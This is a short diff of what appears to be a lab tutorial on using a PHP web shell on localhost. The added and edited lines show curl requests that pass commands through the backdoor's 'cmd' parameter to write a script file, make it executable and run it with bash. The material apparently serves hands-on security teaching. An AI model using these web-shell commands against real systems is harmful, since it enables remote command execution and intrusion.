@@ -46,13 +46,14 @@ Note that the Get Request Parameter 'cmd' contains the string to be executed. To
 
 ### Script 
 
-1. 
+1. Try using your webshell and echo to create a script.sh file that has an arbitrary command in it.
+
 ```sh
 curl "http://127.0.0.1:8090/simple-backdoor.php?cmd=echo+echo+roxi+rules+the+world+>+script.sh"
 curl "http://127.0.0.1:8090/simple-backdoor.php?cmd=echo+echo+roxi+rules+the+world+>+script.sh"
 ```
 
-2. Make it executable 'curl "http://127.0.0.1:8090/simple-backdoor.php?cmd=chmod+755+script.sh"`
+2. Make it executable `curl "http://127.0.0.1:8090/simple-backdoor.php?cmd=chmod+755+script.sh"`
 
 3. Run the script `curl "http://127.0.0.1:8090/simple-backdoor.php?cmd=bash+script.sh"`
 
